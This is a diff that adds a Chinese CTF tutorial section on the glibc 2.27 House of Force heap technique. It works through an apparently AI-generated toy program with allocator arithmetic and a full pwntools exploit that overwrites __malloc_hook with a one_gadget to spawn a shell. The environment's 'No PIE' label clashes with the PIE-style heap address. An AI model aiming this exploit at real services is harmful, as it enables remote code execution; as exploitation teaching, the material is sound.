@@ -588,3 +588,354 @@ nb = target - top_chunk_addr - 0x10;
 ```
 
 其中 `0x10` 用于抵消 64 位下 chunk header，使第二次 `malloc` 返回的**用户指针**正好落在 `target`。实际写 exp 时，要区分 `nb` 和 `malloc` 参数 `req`，并注意目标地址对齐、tcache 截胡以及 glibc 版本限制。
+
+## 例题
+
+只讲理论并不能保证实战能打出来，所以这里我用AI生成了一道例题，将就看一下吧，过一遍使用方法，重在理解
+
+### 一、题目环境
+
+```text
+Arch:     amd64-64-little
+RELRO:    Partial RELRO
+Stack:    Canary found
+NX:       NX enabled
+PIE:      No PIE
+libc:     glibc 2.27
+```
+
+已知泄露（假设题目通过 show 或其他方式给出）：
+
+```text
+heap_base = 0x555555559000
+libc_base = 0x7f8a3c000000
+```
+
+libc 偏移：
+
+```text
+__malloc_hook = libc_base + 0x3ebc30 = 0x7f8a3c3ebc30
+one_gadget    = libc_base + 0x4f322  = 0x7f8a3c04f322
+```
+
+目标：**覆写 `__malloc_hook` 为 `one_gadget`，再触发一次 `malloc`。**
+
+---
+
+### 二、程序核心逻辑
+
+```c
+char *chunks[16];
+int cnt = 0;
+
+void add() {
+    long size;
+    printf("size: ");
+    scanf("%ld", &size);
+    chunks[cnt] = malloc(size);
+    printf("data: ");
+    read(0, chunks[cnt], 0x10);   // 固定读 0x10 字节
+    cnt++;
+}
+
+void edit() {
+    int idx;
+    printf("idx: ");
+    scanf("%d", &idx);
+    printf("data: ");
+    read(0, chunks[idx], 0x100);  // 固定读 0x100 字节，可溢出
+}
+```
+
+关键点：
+
+- `add` 的 `size` 用 `long` 读，**允许传入极大值**——这是 HOF 的前提；
+- `edit` 固定读 `0x100` 字节，**可以溢出到 top chunk 的 size 字段**；
+- `add` 的 `read` 固定读 `0x10` 字节，所以 `add(0x10)` 时正好能把 `0x10` 字节写到返回的用户指针处——这就是最后写 `one_gadget` 的机会。
+
+---
+
+### 三、关键地址表（先记住这 6 个）
+
+```text
+初始 top chunk 头地址        0x555555559000
+第一次 add(0x20) 后 top      0x555555559030
+chunk 0 用户区               0x555555559010
+top chunk size 字段          0x555555559038
+__malloc_hook               0x7f8a3c3ebc30
+one_gadget                  0x7f8a3c04f322
+```
+
+---
+
+### 四、第一步：add(0x20)，建立溢出点
+
+```text
+malloc(0x20)
+  request2size(0x20) = (0x20 + 0x17) & ~0xf = 0x30
+  victim    = av->top = 0x555555559000
+  remainder = 0x555555559000 + 0x30 = 0x555555559030   ← 新 top
+  av->top   = 0x555555559030
+  返回用户指针 = chunk2mem(victim) = 0x555555559010
+```
+
+此时内存：
+
+```text
+0x555555559000  chunk 0 header
+0x555555559010  chunk 0 用户区（0x20 字节）
+0x555555559030  top chunk header        ← 新 top
+0x555555559038  top chunk size 字段
+```
+
+---
+
+### 五、第二步：edit(0)，篡改 top size = -1
+
+`edit(0)` 从 `chunks[0] = 0x555555559010` 开始写 `0x100` 字节。要覆盖到 top size 字段，需要偏移：
+
+```text
+top size 字段地址 - chunk 0 用户区地址
+= 0x555555559038 - 0x555555559010
+= 0x28
+```
+
+所以 payload 布局：
+
+```text
+偏移 0x00 ~ 0x1f : chunk 0 用户数据       ← 填 'A'*0x20
+偏移 0x20 ~ 0x27 : top chunk prev_size    ← 填 p64(0)
+偏移 0x28 ~ 0x2f : top chunk size 字段    ← 填 p64(0xffffffffffffffff)
+偏移 0x30 ~ 0xff : 溢出到 top 用户区，填 'B'
+```
+
+```python
+payload  = b'A' * 0x20
+payload += p64(0)
+payload += p64(0xffffffffffffffff)
+payload += b'B' * (0x100 - 0x30)
+```
+
+写入后，`chunksize(top)` 读出来是：
+
+```text
+0xffffffffffffffff & ~0x7 = 0xfffffffffffffff8
+```
+
+这个值极大，`size >= nb + MINSIZE` 必然成立——**HOF 的检查被绕过**。
+
+---
+
+### 六、第三步：算 nb 和 req
+
+核心公式再写一遍：
+
+```text
+nb = target - top - 0x10
+```
+
+代入：
+
+```text
+top    = 0x555555559030
+target = 0x7f8a3c3ebc30
+
+nb = 0x7f8a3c3ebc30 - 0x555555559030 - 0x10
+   = 0x2a34e6e92c00 - 0x10
+   = 0x2a34e6e92bf0
+```
+
+验证 `nb`：
+
+```text
+nb % 0x10 == 0                      ✓
+nb >= MINSIZE (0x20)                ✓
+nb 极大，无符号比较下能通过检查       ✓
+```
+
+反推 `malloc` 参数：
+
+```text
+request2size(req) = (req + 0x17) & ~0xf
+令 request2size(req) = nb = 0x2a34e6e92bf0
+则 req = nb - 0x10 = 0x2a34e6e92be0
+```
+
+验证：
+
+```text
+(0x2a34e6e92be0 + 0x17) & ~0xf
+= 0x2a34e6e92bf7 & ~0xf
+= 0x2a34e6e92bf0 == nb   ✓
+```
+
+---
+
+### 七、第四步：add(req)，搬运 top
+
+```text
+malloc(0x2a34e6e92be0)
+  request2size = 0x2a34e6e92bf0 = nb
+  victim    = av->top = 0x555555559030
+  size      = chunksize(victim) = 0xfffffffffffffff8
+  检查 size >= nb + MINSIZE        ✓
+  remainder = 0x555555559030 + 0x2a34e6e92bf0
+            = 0x7f8a3c3ebc20       ← 新 top
+  av->top   = 0x7f8a3c3ebc20
+  返回用户指针 = 0x555555559040（这个值我们不用）
+```
+
+验证新 top：
+
+```text
+0x555555559030 + 0x2a34e6e92bf0
+= 0x7f8a3c3ebc20
+= target - 0x10    ✓
+```
+
+注意：**第一次 add(req) 返回的指针不是 target，只是用来把 top 搬过去。**
+
+---
+
+### 八、第五步：add(0x10)，返回 __malloc_hook
+
+```text
+malloc(0x10)
+  request2size(0x10) = 0x20
+  victim    = av->top = 0x7f8a3c3ebc20
+  size      = chunksize(victim) = 剩下的极大值
+  检查 size >= 0x20 + 0x20         ✓
+  remainder = 0x7f8a3c3ebc20 + 0x20 = 0x7f8a3c3ebc40   ← 新 top
+  av->top   = 0x7f8a3c3ebc40
+  返回用户指针 = chunk2mem(0x7f8a3c3ebc20)
+            = 0x7f8a3c3ebc20 + 0x10
+            = 0x7f8a3c3ebc30
+            = __malloc_hook        ✓✓✓
+```
+
+这一步就是 HOF 的“命中”：**第二次小分配返回的指针精确等于目标地址。**
+
+而 `add` 的 `read(0, ptr, 0x10)` 正好会往 `__malloc_hook` 写 `0x10` 字节，直接发 `p64(one_gadget) + p64(0)` 即可。
+
+---
+
+### 九、第六步：触发
+
+再调一次 `add(0x10)`，`malloc` 会先检查 `__malloc_hook`，非空则调用：
+
+```text
+__malloc_hook(0x10, caller) → one_gadget
+```
+
+约束满足就拿到 shell。
+
+---
+
+### 十、完整 EXP
+
+```python
+from pwn import *
+
+io = remote('127.0.0.1', 9999)
+# io = process('./hof_demo')
+
+# ---------- 已知泄露 ----------
+heap_base = 0x555555559000
+libc_base = 0x7f8a3c000000
+
+malloc_hook = libc_base + 0x3ebc30
+one_gadget  = libc_base + 0x4f322
+
+# ---------- Step 1: add(0x20) ----------
+io.sendlineafter(b'> ', b'1')
+io.sendlineafter(b'size: ', b'32')
+io.sendlineafter(b'data: ', b'A' * 0x10)
+
+# ---------- Step 2: edit(0) 篡改 top size ----------
+payload  = b'A' * 0x20
+payload += p64(0)
+payload += p64(0xffffffffffffffff)
+payload += b'B' * (0x100 - 0x30)
+
+io.sendlineafter(b'> ', b'2')
+io.sendlineafter(b'idx: ', b'0')
+io.send(payload)
+
+# ---------- Step 3: 计算 nb / req ----------
+top = heap_base + 0x30                 # 0x555555559030
+nb  = malloc_hook - top - 0x10         # 0x2a34e6e92bf0
+req = nb - 0x10                        # 0x2a34e6e92be0
+
+# ---------- Step 4: 邪恶分配，搬运 top ----------
+io.sendlineafter(b'> ', b'1')
+io.sendlineafter(b'size: ', str(req).encode())
+io.sendlineafter(b'data: ', b'X' * 0x10)
+
+# ---------- Step 5: 目标分配，返回 __malloc_hook ----------
+io.sendlineafter(b'> ', b'1')
+io.sendlineafter(b'size: ', b'16')
+io.sendlineafter(b'data: ', p64(one_gadget) + p64(0))
+
+# ---------- Step 6: 触发 ----------
+io.sendlineafter(b'> ', b'1')
+io.sendlineafter(b'size: ', b'16')
+io.sendlineafter(b'data: ', b'Y' * 0x10)
+
+io.interactive()
+```
+
+---
+
+### 十一、最容易错的三个地方
+
+#### 1. 偏移 `0x28` 是怎么来的
+
+```text
+top size 字段 = top header + 0x8
+             = 0x555555559030 + 0x8
+             = 0x555555559038
+
+chunk 0 用户区起点 = 0x555555559010
+
+偏移 = 0x555555559038 - 0x555555559010 = 0x28
+```
+
+不是 `0x20`，因为中间还隔着 top 的 `prev_size`（8 字节）。
+
+#### 2. `nb` 和 `req` 不是同一个东西
+
+```text
+nb  = target - top - 0x10      ← 从 top 切走的 chunk 总大小
+req = nb - 0x10                ← 传给 malloc 的字节数
+```
+
+`request2size(req) == nb` 才是真正的关系。直接 `malloc(nb)` 会多切 `0x10` 字节，导致新 top 落在 `target - 0x20`，第二次分配返回 `target - 0x10`，**打偏**。
+
+#### 3. 第一次分配不返回 target
+
+```text
+第一次 add(req)：返回 0x555555559040（老的 top 用户区），
+                 作用只是把 av->top 从 0x555555559030 搬到 0x7f8a3c3ebc20。
+
+第二次 add(0x10)：从 0x7f8a3c3ebc20 切出 0x20，
+                  返回 chunk2mem(0x7f8a3c3ebc20) = 0x7f8a3c3ebc30 = __malloc_hook。
+```
+
+很多人第一次写 HOF 会把 `malloc(req)` 的返回值当成目标，结果写偏。
+
+---
+
+### 十二、复盘
+
+```text
+1. add(0x20)                         → 建立溢出点
+2. edit(0, 'A'*0x28 + p64(-1))       → 篡改 top size
+3. nb = target - top - 0x10          → 算切走多少
+4. add(nb - 0x10)                    → 搬运 top 到 target - 0x10
+5. add(0x10)                         → 返回 target
+6. 写 one_gadget，再 add 触发
+```
+
+把这六步和上面的数字对一遍，House of Force 就真正理解了
+
+
